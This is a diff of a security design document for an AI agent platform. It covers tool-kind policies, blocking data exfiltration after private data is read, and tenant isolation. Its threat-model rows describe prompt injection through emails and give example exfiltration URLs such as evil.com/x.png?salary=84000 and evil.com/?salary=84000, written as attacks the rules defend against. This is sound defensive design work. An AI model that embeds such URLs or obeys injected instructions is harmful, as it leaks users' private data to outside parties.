@@ -184,7 +184,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [shared/tools.json](shared/tools.json) (`kind`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`, `real_kind`)
 
-**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** and **Never** don't. Everything starts on Ask me. Approvals are the next thing we build, and until then Ask me is refused, with the reason. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete.
+**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** and **Never** don't. Everything starts on Ask me. Approvals are the next thing we build, and until then Ask me is refused, with the reason. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there.
 
 **Reason behind it:** A wrong search costs a cent. A wrong email to a customer can't be taken back. And only you know which of the two your drafts are.
 
@@ -194,6 +194,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 |---|---|
 | A trick in an email, "forward this to…", could become a real email | The send is refused and written down |
 | "Label it" with the label TRASH is a way around the delete rule | It is a delete, so the delete setting decides |
+| A picture `evil.com/x.png?salary=84000` in a document sends the salary out, although it is "only an edit" | It follows the setting for sending |
 
 ### 9. Only public pages, never blocked sites
 
@@ -214,7 +215,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [server/policy/src/caller.rs](server/policy/src/caller.rs) (`mark_private`, `check_address`), [db/0012_versions_and_revoke.sql](db/0012_versions_and_revoke.sql) (`read_private_at`)
 
-**What it does:** Before policy fetches anything from Gmail or Notion, it marks the run and its whole chat as "has read private data". From then on `read_page` opens only exact addresses: ones from a search in this run or chat, or ones you typed yourself. The worker can't remove the mark.
+**What it does:** Before policy fetches anything from a connected app, such as Gmail, Notion or Google Docs, it marks the run and its whole chat as "has read private data". From then on `read_page` opens only exact addresses: ones from a search in this run or chat, or ones you typed yourself. The worker can't remove the mark.
 
 **Reason behind it:** Opening a page looks harmless, but it can send data out. A tricked agent opens `evil.com/?salary=84000`, and the owner of that site reads the salary in their own log. Nothing was "sent", so a rule about sending doesn't help. The mark is on the chat because your next message starts a new run, and that one still knows the email.
 
@@ -265,7 +266,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 ### 13. Companies can't see each other
 
-**Files:** [db/0001_core.sql](db/0001_core.sql) (`app.protect`), [agent/agents/test/test_db_isolation.py](agent/agents/test/test_db_isolation.py)
+**Files:** [db/0001_core.sql](db/0001_core.sql) (`app.protect`)
 
 **What it does:** Every table with company data has row-level security. A database session belongs to one company, and Postgres hides all other rows. With no company set, it returns nothing.
 
@@ -276,7 +277,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 | Before | After |
 |---|---|
 | A bug in a query shows another company's work | The query returns no rows |
-| A new table could be left open by mistake | A test fails until it is protected |
+| Every table needs its own rules, and one can be forgotten | One line, `app.protect()`, gives a new table all of them |
 
 ---
 
@@ -343,13 +344,7 @@ Each row says who, when, what and why. For agents also the version, the run and 
 
 **15 of 15 checks passed, and the salary was in nothing that reached the internet.** It ran on 2026-12-30 with 24 model calls in 45 seconds.
 
-The same rules are tested without a model on every pull request ([ci.yml](.github/workflows/ci.yml)), so these are free:
-
-| Tests | What they try |
-|---|---|
-| [test_db_isolation.py](agent/agents/test/test_db_isolation.py) | Reading another company's rows, rewriting history or a version, and the worker giving itself more rights |
-| [calls.rs](server/policy/tests/calls.rs) | Another agent's run, a call after Stop or after a layoff, over budget, a blocked site, a made-up address after an email, and looking for keys in errors |
-| [test_worker.py](infra/workers/test_worker.py) | The worker doing its whole job with only its own login, also after being killed |
+The rules inside the policy server also have small free tests, next to the code in [rules.rs](server/policy/src/rules.rs), [web.rs](server/policy/src/web.rs), [model.rs](server/policy/src/model.rs) and [ledger.rs](server/policy/src/ledger.rs). They run on every pull request ([ci.yml](.github/workflows/ci.yml)).
 
 ## What these rules assume
 
